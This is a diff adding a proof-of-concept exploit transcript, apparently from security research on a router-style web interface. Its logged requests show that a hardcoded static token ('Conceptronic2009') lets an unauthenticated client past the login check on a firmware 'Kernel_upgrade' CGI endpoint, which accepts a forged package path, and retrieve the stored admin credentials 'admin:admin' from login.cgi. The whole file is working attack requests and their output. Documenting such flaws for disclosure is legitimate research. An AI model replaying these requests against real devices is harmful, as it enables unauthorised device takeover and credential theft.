@@ -1,0 +1,26 @@
+# B10-08 PoC transcript 2026-12-29T11:22:11+0800 - guest http://192.168.0.35/ via 127.0.0.1:58615
+# Each request is sent by a plain HTTP client: no cookie, no login, no credentials.
+[11:22:42] 00_get_index: GET /
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.13 s, 212 body bytes
+[11:24:41] 01_gate_no_token: GET /cgi-bin/setup.cgi?Kernel_upgrade&/tmp/forged.tar&1798514681802
+    same request without the static token
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.29 s, 319 body bytes
+    ---- no token: response body after the constant <BODY> header ----
+    | <script type=text/javascript>document.cookie = "2L:";</script>
+    | <script type=text/javascript>location.replace ('/login.htm');</script>
+[11:24:42] 02_gate_token_no_cookie: GET /cgi-bin/setup.cgi?Kernel_upgrade&/tmp/forged.tar&1798514682098&Conceptronic2009
+    static token appended, still no cookie/session
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.31 s, 203 body bytes
+    ---- token, no cookie (no package uploaded yet -> vendor answers "no"): response body after the constant <BODY> header ----
+    | no
+    | </BODY></HTML>
+[11:24:42] 03_login_cgi_webmaster: GET /cgi-bin/login.cgi?webmaster&1&Conceptronic2009
+    what login.js fetches and compares in the browser
+    request header: no Cookie header, no Authorization header (unauthenticated client)
+    -> HTTP/1.0 200 OK in 0.3 s, 96 body bytes
+    ---- stored web credentials: response body after the constant <BODY> header ----
+    | admin:admin
+    | </BODY></HTML>
